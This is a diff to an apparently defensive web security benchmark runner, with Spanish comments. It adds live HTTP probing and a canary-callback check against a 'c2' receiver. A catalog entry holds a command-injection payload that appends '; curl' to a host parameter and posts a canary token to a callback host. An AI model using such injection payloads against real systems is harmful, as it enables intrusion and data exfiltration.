@@ -17,13 +17,19 @@
 
 from __future__ import annotations
 
+import json
 import os
+import urllib.error
+import urllib.parse
+import urllib.request
 import uuid
-from typing import Any, Dict, List, Optional
+from typing import Any, Dict, List, Optional, Tuple
 
 from .schema import (
     TestCaseDef,
+    ProbeDef,
     TestCaseResult,
+    AttemptLog,
     BenchmarkSummary,
     STATUS_CONTROL_EFECTIVO,
     STATUS_CONTROL_FALLIDO,
@@ -163,9 +169,9 @@ def _default_catalog() -> List[Dict[str, Any]]:
                 {
                     "probe_id": "p-ping-rce",
                     "description": "Inyección de comando con callback canario",
-                    "method": "POST",
+                    "method": "GET",
                     "requires_canary": True,
-                    "params": {"host": "127.0.0.1; curl {receiver_callback}/log?t={canary_token}"},
+                    "params": {"host": "127.0.0.1; curl -s {receiver_callback}/data -d canary={canary_token}"},
                 }
             ],
         },
@@ -307,37 +313,120 @@ class BenchmarkRunner:
         en self.receiver_url; el payload usa self.receiver_callback_url como
         destino alcanzable desde la víctima.
         """
+        attempts: List[AttemptLog] = []
+        defect_found = False
+        probe_error = False
+        evidence_parts: List[str] = []
+        crit = case.qa_pass_criteria
+
+        for idx, probe in enumerate(case.probes, start=1):
+            token = self._new_canary_token() if probe.requires_canary else None
+            try:
+                status_code, body = self._send_probe(case.endpoint, probe, token)
+            except Exception as exc:
+                probe_error = True
+                attempts.append(AttemptLog(
+                    attempt_number=idx, probe_id=probe.probe_id,
+                    request_summary=f"{probe.method} {case.endpoint}",
+                    notes=f"error de red: {exc}",
+                ))
+                evidence_parts.append(f"[{probe.probe_id}] error de red: {exc}")
+                continue
+
+            probe_defect = False
+            notes: List[str] = [f"HTTP {status_code}"]
+
+            # 1) Patrones prohibidos (recursivo si el cuerpo es JSON)
+            parsed = self._maybe_json(body)
+            forbidden = crit.find_forbidden(parsed if parsed is not None else body)
+            if forbidden:
+                probe_defect = True
+                notes.append(f"patrones prohibidos: {forbidden}")
+
+            # 2) Status esperado: si se definió y NO se cumple -> defecto
+            if crit.expected_http_status and status_code not in crit.expected_http_status:
+                probe_defect = True
+                notes.append(f"status inesperado (esperaba {crit.expected_http_status})")
+
+            # 3) Callback canario: si el token llegó al receptor -> defecto
+            callback = False
+            if token is not None and crit.forbidden_canary_callback:
+                callback = self._canary_callback_received(token)
+                if callback:
+                    probe_defect = True
+                    notes.append("callback canario recibido en el receptor c2")
+
+            if probe_defect:
+                defect_found = True
+            attempts.append(AttemptLog(
+                attempt_number=idx, probe_id=probe.probe_id,
+                request_summary=f"{probe.method} {case.endpoint}",
+                http_status=status_code, canary_token=token,
+                canary_callback_received=callback, defect_detected=probe_defect,
+                notes="; ".join(notes),
+            ))
+            evidence_parts.append(f"[{probe.probe_id}] " + "; ".join(notes))
+
+        status = self._decide_status(defect_found=defect_found, probe_error=probe_error)
+        return TestCaseResult(
+            case_id=case.id,
+            name=case.name,
+            validation_level=case.validation_level,
+            endpoint=case.endpoint,
+            rule_to_verify=case.rule_to_verify,
+            overall_status=status,
+            attempts_used=len(attempts),
+            iteration_limit=case.iteration_limit,
+            defect_count=sum(1 for a in attempts if a.defect_detected),
+            cwe=case.cwe,
+            summary_evidence=" | ".join(evidence_parts) or "sin sondas",
+            attempts=attempts,
+        )
+
+    # ------------------------------------------------------------------ #
+    # Auxiliares HTTP
+    # ------------------------------------------------------------------ #
+    def _send_probe(
+        self, endpoint: str, probe: ProbeDef, token: Optional[str]
+    ) -> Tuple[int, str]:
+        """Envía una sonda y devuelve (status_code, cuerpo). Lanza en error de red."""
+        url = self.base_url + endpoint
+        params = probe.params or {}
+        if token is not None:
+            params = self._replace_canary_recursive(params, token)
+
+        method = (probe.method or "GET").upper()
+        data = None
+        if method == "GET":
+            if params:
+                url = url + "?" + urllib.parse.urlencode(params, doseq=True)
+        else:
+            data = urllib.parse.urlencode(params, doseq=True).encode()
+
+        req = urllib.request.Request(url, data=data, method=method)
+        for k, v in (probe.headers or {}).items():
+            req.add_header(k, str(v))
         try:
-            # La lógica HTTP real (peticiones a self.base_url + evaluación del
-            # receptor en self.receiver_url) se implementa aquí. El esqueleto
-            # marca el caso como ERROR cuando no hay ejecución efectiva.
-            return TestCaseResult(
-                case_id=case.id,
-                name=case.name,
-                validation_level=case.validation_level,
-                endpoint=case.endpoint,
-                rule_to_verify=case.rule_to_verify,
-                overall_status=STATUS_ERROR,
-                attempts_used=0,
-                iteration_limit=case.iteration_limit,
-                defect_count=0,
-                cwe=case.cwe,
-                summary_evidence="Ejecución en vivo no realizada (esqueleto / sin servidor).",
-            )
-        except Exception as exc:  # pragma: no cover - defensivo
-            return TestCaseResult(
-                case_id=case.id,
-                name=case.name,
-                validation_level=case.validation_level,
-                endpoint=case.endpoint,
-                rule_to_verify=case.rule_to_verify,
-                overall_status=STATUS_ERROR,
-                attempts_used=0,
-                iteration_limit=case.iteration_limit,
-                defect_count=0,
-                cwe=case.cwe,
-                summary_evidence=f"Error durante la ejecución: {exc}",
-            )
+            with urllib.request.urlopen(req, timeout=10) as r:
+                return r.status, r.read().decode("utf-8", "replace")
+        except urllib.error.HTTPError as e:
+            # Respuesta HTTP válida con código de error (401/403/etc): no es fallo de red
+            return e.code, e.read().decode("utf-8", "replace")
+
+    @staticmethod
+    def _maybe_json(body: str) -> Any:
+        try:
+            return json.loads(body)
+        except Exception:
+            return None
+
+    def _canary_callback_received(self, token: str) -> bool:
+        """Consulta el receptor c2 (self.receiver_url) para ver si llegó el token."""
+        try:
+            with urllib.request.urlopen(self.receiver_url + "/log", timeout=5) as r:
+                return token in r.read().decode("utf-8", "replace")
+        except Exception:
+            return False
 
     # ------------------------------------------------------------------ #
     # Agregación de métricas
